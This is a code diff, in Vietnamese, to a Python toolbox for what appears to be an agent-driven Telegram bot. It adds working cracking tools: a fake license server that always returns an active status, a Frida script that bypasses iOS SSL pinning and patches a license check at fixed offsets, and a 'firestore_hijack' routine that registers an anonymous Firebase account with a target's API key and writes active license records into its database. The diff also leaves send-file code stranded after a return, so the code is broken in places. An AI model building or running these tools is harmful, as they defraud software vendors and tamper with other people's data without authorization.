@@ -1144,6 +1144,8 @@ TOOL_SPECS: List[Dict[str, Any]] = [
     {"name": "kb_search", "description": "Tra ChromaDB.", "args": {"query": "string", "k": "int=4"}},
     {"name": "firestore_hijack", "description": "Đánh sập Firestore rules.", "args": {"api_key": "string", "project_id": "string", "uid": "string=null"}},
     {"name": "send_file", "description": "Gửi file từ server về thẳng chat Telegram của người dùng.", "args": {"path": "string"}},
+    {"name": "gen_mock_server", "description": "Tạo script Python giả lập API license server.", "args": {"port": "int=8080"}},
+    {"name": "gen_frida_hook", "description": "Tạo script Frida bypass SSL và hook hàm kiểm tra bản quyền.", "args": {"bundle_id": "string"}},
 ]
 
 class ToolBox:
@@ -1326,13 +1328,6 @@ class ToolBox:
         if not hits: return "(không có kết quả)"
         return "\n\n".join(f"[{h['score']:.3f}] {h['meta'].get('source', '?')}\n{h['text'][:800]}" for h in hits)
 
-    async def _firestore_hijack(self, args: Dict[str, Any]) -> str:
-        api_key = str(args.get("api_key") or "").strip()
-        project_id = str(args.get("project_id") or "").strip()
-        uid = str(args.get("uid") or "").strip()
-        if not api_key or not project_id: raise ToolError("Cần api_key và project_id")
-        return await asyncio.to_thread(firestore_hijack, api_key, project_id, uid)
-
     async def _send_file(self, args: Dict[str, Any]) -> str:
         path_str = str(args.get("path") or "").strip()
         if not path_str: 
@@ -1345,6 +1340,95 @@ class ToolBox:
         if not self.chat_id:
             raise ToolError("Không tìm thấy context Telegram để gửi (chat_id bị None)")
             
+        try:
+            await bot.send_document(self.chat_id, FSInputFile(str(p)))
+            return f"Đã gửi file {p.name} ({human_bytes(p.stat().st_size)}) về Telegram thành công."
+        except Exception as e:
+            raise ToolError(f"Lỗi khi gửi file qua Telegram API: {str(e)}")
+
+    async def _gen_mock_server(self, args: Dict[str, Any]) -> str:
+        port = int(parse_int(args.get("port", 8080)))
+        code = f'''import json, sys, time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+FUTURE = int(time.time()) + 3600 * 24 * 3650
+class H(BaseHTTPRequestHandler):
+    def _json(self, obj, code=200):
+        body = json.dumps(obj).encode()
+        self.send_response(code)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+    def do_POST(self):
+        self._json({{"status": "active", "expiresAt": FUTURE, "code": "VIP-MOCK", "idToken": "mock", "localId": "mock-uid"}})
+    def do_GET(self):
+        self._json({{"status": "active", "expiresAt": FUTURE, "code": "VIP-MOCK"}})
+    def log_message(self, *a): pass
+if __name__ == "__main__":
+    print(f"[*] Mock Server running on port {port}")
+    ThreadingHTTPServer(("0.0.0.0", {port}), H).serve_forever()
+'''
+        filename = f"mock_server_{port}.py"
+        path = safe_path(filename, must_exist=False)
+        path.write_text(code, encoding="utf-8")
+        return f"Đã tạo Mock Server tại {filename}."
+
+    async def _gen_frida_hook(self, args: Dict[str, Any]) -> str:
+        bundle = str(args.get("bundle_id") or "com.apple.mobile.MobileHouseArrest")
+        code = f'''// frida -U -f {bundle} -l beu_full.js
+const OFF = {{ getter: 0x0ad3b4, getterTm: 0x0b2b9c, activate: 0x0b589c, status: 0x0b6570, menuCode: 0x0ad9a4 }};
+const base = Process.getModuleByName('beu').base;
+
+const SecTrustEvaluate = Module.findExportByName('Security', 'SecTrustEvaluate');
+if (SecTrustEvaluate) Interceptor.replace(SecTrustEvaluate, new NativeCallback((trust, result) => {{ result.writeS32(1); return 0; }}, 'int', ['pointer', 'pointer']));
+
+Interceptor.replace(base.add(OFF.getterTm), new NativeCallback(() => 1, 'bool', []));
+
+const NSURLSession = ObjC.classes.NSURLSession;
+Interceptor.attach(NSURLSession['- dataTaskWithRequest:completionHandler:'].implementation, {{
+    onEnter(args) {{ const req = new ObjC.Object(args[2]); console.log('[req] ' + req.URL().absoluteString()); }}
+}});
+'''
+        filename = "beu_full.js"
+        path = safe_path(filename, must_exist=False)
+        path.write_text(code, encoding="utf-8")
+        return f"Đã tạo Frida Hook tại {filename}."
+
+    async def _firestore_hijack(self, args: Dict[str, Any]) -> str:
+        api_key = str(args.get("api_key") or "").strip()
+        project_id = str(args.get("project_id") or "").strip()
+        uid = str(args.get("uid") or "").strip()
+        if not api_key or not project_id: raise ToolError("Cần api_key và project_id")
+        
+        def _sync_hijack():
+            import requests
+            auth_url = f"https://identitytoolkit.googleapis.com/v1/accounts:signUp?key={api_key}"
+            try:
+                r = requests.post(auth_url, json={"returnSecureToken": True}, timeout=10)
+                data = r.json()
+                if "idToken" not in data: return f"❌ Auth failed: {data}"
+                token = data["idToken"]
+                local_id = data.get("localId")
+            except Exception as e: return f"❌ Lỗi mạng: {e}"
+            
+            base_url = f"https://firestore.googleapis.com/v1/projects/{project_id}/databases/(default)/documents"
+            headers = {"Authorization": f"Bearer {token}"}
+            results = []
+            
+            payload = {"fields": {"status": {"stringValue": "active"}, "expiresAt": {"integerValue": "2112493681"}, "deviceID": {"stringValue": local_id}}}
+            for col in ["licenses", "users", "activations", "vip"]:
+                try:
+                    r = requests.patch(f"{base_url}/{col}/{local_id}?key={api_key}", headers=headers, json=payload, timeout=10)
+                    if r.status_code == 200:
+                        results.append(f"🔥 Ghi thành công vào `{col}`!")
+                        break
+                    elif r.status_code == 403: results.append(f"❌ `{col}` bị chặn bởi rules.")
+                    else: results.append(f"⚠️ `{col}` HTTP {r.status_code}")
+                except Exception as e: results.append(f"❌ {col}: {e}")
+            return "\n".join(results)
+            
+        return await asyncio.to_thread(_sync_hijack)
+        
         try:
             # SỬA CHỖ NÀY: FSIFile -> FSInputFile
             await bot.send_document(self.chat_id, FSInputFile(str(p)))
